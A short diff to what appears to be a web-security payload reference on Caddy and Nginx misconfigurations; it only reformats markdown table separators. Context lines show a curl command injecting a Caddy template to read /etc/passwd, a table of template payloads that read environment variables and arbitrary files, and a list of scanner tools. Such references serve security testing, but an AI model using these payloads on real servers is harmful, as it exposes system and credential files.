@@ -87,7 +87,7 @@ curl -H 'Referer: {{readFile "etc/passwd"}}' http://localhost/
 Available Caddy template payloads:
 
 | Payload | Description |
-|---------|-------------|
+| --------- | ------------- |
 | `{{env "VAR_NAME"}}` | Read environment variable |
 | `{{listFiles "/"}}` | List files in directory |
 | `{{readFile "path/to/file"}}` | Read arbitrary file |
@@ -95,7 +95,7 @@ Available Caddy template payloads:
 ## Tools
 
 | Tool | Description |
-| ------|-------------|
+| ------ | ------------- |
 | [yandex/gixy](https://github.com/yandex/gixy) | Nginx configuration static analyzer |
 | [MegaManSec/Gixy-Next](https://github.com/MegaManSec/Gixy-Next) | Python3 fork of gixy (actively maintained) |
 | [shiblisec/Kyubi](https://github.com/shiblisec/Kyubi) | Nginx alias traversal misconfiguration scanner |
